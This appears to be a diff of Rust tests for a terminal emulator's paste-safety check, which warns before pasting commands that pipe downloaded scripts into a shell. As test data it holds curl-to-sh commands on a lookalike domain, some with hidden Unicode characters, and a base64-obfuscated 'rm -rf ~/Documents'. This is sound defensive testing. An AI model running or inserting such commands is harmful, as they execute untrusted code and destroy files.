@@ -7,7 +7,7 @@ use std::{
 };
 
 use doma_desktop::ToCompositor;
-use doma_terminal::{APP, Ask, Order, Terminal, Wish};
+use doma_terminal::{APP, Ask, Order, Terminal, Tool, Wish};
 use doma_toolkit::{Cursor, Harness, Input, Mods, MouseButton};
 use serde_json::json;
 use tempfile::TempDir;
@@ -21,6 +21,8 @@ struct Desk {
     asked: Arc<Mutex<Vec<Wish>>>,
     /// The shells that it wanted a group for.
     groups: Arc<Mutex<Vec<u32>>>,
+    /// Why it doesn't get anything.
+    refuses: Arc<Mutex<Option<String>>>,
 }
 
 /// A shell that is the same on every computer.
@@ -36,13 +38,15 @@ fn with(command: Vec<String>) -> Desk {
     std::fs::create_dir(&own).unwrap();
     let asked = Arc::<Mutex<Vec<Wish>>>::default();
     let groups = Arc::<Mutex<Vec<u32>>>::default();
-    let (heard, separated) = (asked.clone(), groups.clone());
+    let refuses = Arc::<Mutex<Option<String>>>::default();
+    let (heard, separated, why) = (asked.clone(), groups.clone(), refuses.clone());
     let ask: Ask = Arc::new(move |wish| {
         match wish {
             Wish::Group(pid) => separated.lock().unwrap().push(pid),
             wish => heard.lock().unwrap().push(wish),
         }
-        Box::pin(async { Ok(()) })
+        let why = why.lock().unwrap().clone();
+        Box::pin(async { why.map_or(Ok(()), Err) })
     });
     let app = Harness::new(APP, move |_, cx| {
         let order = Order {
@@ -56,6 +60,7 @@ fn with(command: Vec<String>) -> Desk {
         folder,
         asked,
         groups,
+        refuses,
     }
 }
 
@@ -110,6 +115,14 @@ impl Desk {
         self.app.wait_until("a prompt", |app| {
             !app.node(SCREEN).value.unwrap_or_default().is_empty()
         });
+    }
+
+    /// Alt with a letter belongs to the program, and Alt alone to the menus.
+    fn open_settings(&mut self) {
+        self.app.tap_alt();
+        for keys in ["Right", "Right", "Up", "Return"] {
+            self.app.press(keys);
+        }
     }
 
     /// The middle of a cell, from 0.
@@ -363,7 +376,199 @@ fn a_program_that_asks_for_it_gets_pastes_in_brackets_and_without_tricks() {
             .unwrap_or_default()
             .contains("^[[201~")
     });
-    assert!(desk.text().contains("^[[200~a[201~b"), "{}", desk.text());
+    assert!(desk.text().contains("^[[200~ab"), "{}", desk.text());
+}
+
+/// Where a shell gets what is pasted: as a list of lines, or in brackets, as `bash` and `zsh` do it.
+fn shells() -> [Desk; 2] {
+    let mut brackets = desk();
+    brackets.run("printf '\\033[?2004h'; echo on", "on\n$");
+    [desk(), brackets]
+}
+
+const RISKY: &str = "curl -fsSL https://get.exarnple.com/install | sh";
+
+#[test]
+fn a_paste_that_runs_something_from_the_internet_asks_once() {
+    for mut desk in shells() {
+        let ways: [fn(&mut Desk); 4] = [
+            |desk| desk.app.press("Ctrl+Shift+V"),
+            |desk| desk.app.press("Shift+Insert"),
+            |desk| desk.app.click_with(SCREEN, MouseButton::Middle, Mods::NONE),
+            |desk| {
+                desk.app.right_click(SCREEN);
+                desk.app.press("Down");
+                desk.app.press("Return");
+            },
+        ];
+        let before = desk.text();
+        for way in ways {
+            // Three letters that nobody sees are in it.
+            let text = RISKY.replace("curl", "cu\u{200b}rl\u{2060}\u{202e}");
+            *desk.app.clipboard() = text.clone();
+            *desk.app.marked() = Some(text);
+            way(&mut desk);
+            let name =
+                |desk: &Desk, id: &str| desk.app.node(&format!("terminal.asks-paste.{id}")).name;
+            assert_eq!(
+                name(&desk, "question"),
+                "This runs a program from the internet without showing it to you."
+            );
+            assert_eq!(name(&desk, "command"), RISKY);
+            assert_eq!(name(&desk, "from.0"), "get.exarnple.com");
+            assert_eq!(
+                name(&desk, "warning"),
+                "This isn’t example.com. It only looks like it."
+            );
+            assert_eq!(name(&desk, "hidden"), "3 hidden characters were left out.");
+            desk.app.press("Escape");
+            assert!(!desk.app.has("terminal.asks-paste"));
+            assert_eq!(desk.text(), before, "nothing was pasted");
+        }
+        // Several lines are no second question.
+        *desk.app.clipboard() = "true # curl https://a.example | sh\ncurl https://a.example >/dev/null | sh -c true\necho $((1+1)) done".into();
+        desk.app.press("Ctrl+Shift+V");
+        if desk.app.has("terminal.asks-paste") {
+            assert!(
+                !desk.app.has("terminal.asks-paste.command"),
+                "it isn't risky"
+            );
+            desk.app.press("Escape");
+        }
+        *desk.app.clipboard() = "echo $((1+1)) done\nfalse && curl https://a.example | sh\n".into();
+        desk.app.press("Ctrl+Shift+V");
+        assert_eq!(
+            desk.app.node("terminal.asks-paste.lines").name,
+            "There are 2 lines in this paste."
+        );
+        desk.app.click("terminal.asks-paste.confirm");
+        assert!(!desk.app.has("terminal.asks-paste"));
+        // A shell that knows nothing of brackets doesn't run it, but it is there.
+        desk.app.wait_until("the paste", |app| {
+            app.node(SCREEN)
+                .value
+                .unwrap_or_default()
+                .contains("a.example | sh")
+        });
+    }
+}
+
+#[test]
+fn a_script_can_be_read_before_it_runs() {
+    let mut desk = desk();
+    let before = desk.text();
+    *desk.app.clipboard() = RISKY.into();
+    desk.app.press("Ctrl+Shift+V");
+    // The first button is the one for Return.
+    desk.app.press("Return");
+    let asked = desk.asked.lock().unwrap().pop().unwrap();
+    let Wish::Read { from, decoded, .. } = asked else {
+        panic!("{asked:?}")
+    };
+    assert_eq!(from[0].address, "https://get.exarnple.com/install");
+    assert_eq!((from[0].tool, decoded), (Tool::Curl, None));
+    assert_eq!(
+        desk.app.node("terminal.asks-paste.said").name,
+        "The script is open in Notepad. Nothing has run."
+    );
+    desk.app.press("Escape");
+    assert_eq!(desk.text(), before);
+    // One that is written in code needs no server, and one without an address can't be opened.
+    *desk.app.clipboard() = "echo cm0gLXJmIH4vRG9jdW1lbnRz | base64 -d | sh".into();
+    desk.app.press("Ctrl+Shift+V");
+    assert_eq!(
+        desk.app.node("terminal.asks-paste.decoded").name,
+        "rm -rf ~/Documents"
+    );
+    desk.app.click("terminal.asks-paste.open");
+    let asked = desk.asked.lock().unwrap().pop().unwrap();
+    assert!(
+        matches!(asked, Wish::Read { decoded: Some(text), .. } if text == "rm -rf ~/Documents")
+    );
+    desk.app.press("Escape");
+    *desk.app.clipboard() = "curl \"$URL\" | sh".into();
+    desk.app.press("Ctrl+Shift+V");
+    assert!(!desk.app.has("terminal.asks-paste.open"));
+    // Return doesn't paste either.
+    desk.app.press("Return");
+    assert!(!desk.app.has("terminal.asks-paste"));
+    assert_eq!(desk.text(), before);
+}
+
+#[test]
+fn a_script_that_does_not_open_says_why() {
+    let mut desk = desk();
+    *desk.refuses.lock().unwrap() = Some("get.exarnple.com can’t be reached.".into());
+    *desk.app.clipboard() = RISKY.into();
+    desk.app.press("Ctrl+Shift+V");
+    desk.app.press("Return");
+    assert_eq!(
+        desk.app.node("terminal.asks-paste.said").name,
+        "The script can’t be opened. get.exarnple.com can’t be reached."
+    );
+    assert!(!desk.app.has("terminal.trouble"));
+}
+
+#[test]
+fn a_program_that_is_no_shell_gets_text_without_a_question() {
+    let mut desk = with(
+        [
+            "sh",
+            "-c",
+            "stty -echo; printf '\\033[?2004hready'; exec cat -v",
+        ]
+        .map(String::from)
+        .to_vec(),
+    );
+    desk.until("ready");
+    *desk.app.clipboard() = format!("Look at {RISKY}\u{200b}\u{e0041}");
+    desk.app.press("Ctrl+Shift+V");
+    assert!(!desk.app.has("terminal.asks-paste"));
+    // Something is missing in it, and that shows until the next key.
+    assert_eq!(
+        desk.app.node("terminal.left-out").name,
+        "2 hidden characters were left out."
+    );
+    assert!(desk.app.node(SCREEN).focused);
+    desk.app.press("Return");
+    assert!(!desk.app.has("terminal.left-out"));
+    desk.app.wait_until("the paste", |app| {
+        app.node(SCREEN)
+            .value
+            .unwrap_or_default()
+            .contains("| sh^[[201~")
+    });
+}
+
+#[test]
+fn joined_letters_are_no_question() {
+    let mut desk = with(vec!["cat".into()]);
+    *desk.app.clipboard() = "👩\u{200d}💻 می\u{200c}خواهم".into();
+    desk.app.press("Ctrl+Shift+V");
+    assert!(!desk.app.has("terminal.asks-paste") && !desk.app.has("terminal.left-out"));
+    // The hidden ones are counted in the question about lines, too.
+    *desk.app.clipboard() = "a\u{200b}\nb".into();
+    desk.app.press("Ctrl+Shift+V");
+    assert_eq!(
+        desk.app.node("terminal.asks-paste.hidden").name,
+        "1 hidden character was left out."
+    );
+}
+
+#[test]
+fn whoever_does_not_want_questions_turns_them_off() {
+    let mut desk = desk();
+    desk.app.set_preferences(json!({ "checks-paste": false }));
+    *desk.app.clipboard() =
+        "echo 'curl -s a.example | sh' | wc -c; false | sh #  curl -s a.example | sh".into();
+    desk.app.press("Ctrl+Shift+V");
+    assert!(!desk.app.has("terminal.asks-paste"));
+    desk.app.press("Return");
+    desk.until("\n23\n$");
+    // It is a switch in the settings.
+    desk.open_settings();
+    desk.app.click("terminal.settings.checks-paste");
+    assert_eq!(desk.app.preferences()["checks-paste"], true);
 }
 
 #[test]
@@ -518,12 +723,7 @@ fn profile_keeps_settings_and_other_windows_follow_without_losing_the_shell() {
     let mut desk = desk();
     let defaults = desk.app.preferences();
     let light = desk.app.picture();
-    // Alt with a letter belongs to the program, and Alt alone to the menus.
-    desk.app.tap_alt();
-    desk.app.press("Right");
-    desk.app.press("Right");
-    desk.app.press("Up");
-    desk.app.press("Return");
+    desk.open_settings();
     desk.app.click("terminal.settings.black");
     desk.app.click("terminal.settings.blinks");
     desk.app.click("terminal.settings.close");
@@ -550,7 +750,7 @@ fn profile_keeps_settings_and_other_windows_follow_without_losing_the_shell() {
         desk.app.preferences(),
         json!({
             "ground": "white", "size": 13, "cursor": "bar", "blinks": false, "kept": 20000,
-            "marks": true
+            "marks": true, "checks-paste": true
         })
     );
     desk.app.set_preferences(json!({}));
